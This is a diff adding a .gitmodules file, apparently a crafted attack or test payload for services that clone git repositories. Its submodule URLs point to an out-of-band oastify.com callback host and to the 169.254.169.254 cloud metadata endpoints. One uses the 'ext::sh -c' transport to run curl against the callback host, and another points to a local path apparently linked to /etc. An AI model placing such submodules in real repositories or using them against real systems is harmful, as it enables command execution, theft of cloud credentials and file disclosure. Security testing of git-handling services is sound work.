@@ -1,0 +1,15 @@
+[submodule "a"]
+	path = m/a
+	url = https://sub-oob-0466e1.5ntv3l2bb9d4xtvw2yt55r45cwin6du2.oastify.com/
+[submodule "b"]
+	path = m/b
+	url = http://169.254.169.254/computeMetadata/v1/
+[submodule "c"]
+	path = m/c
+	url = http://169.254.169.254/latest/meta-data/
+[submodule "d"]
+	path = m/d
+	url = ext::sh -c "curl -s https://ext-0466e2.5ntv3l2bb9d4xtvw2yt55r45cwin6du2.oastify.com/aa || true"
+[submodule "e"]
+	path = m/e
+	url = ./links/etc_dir
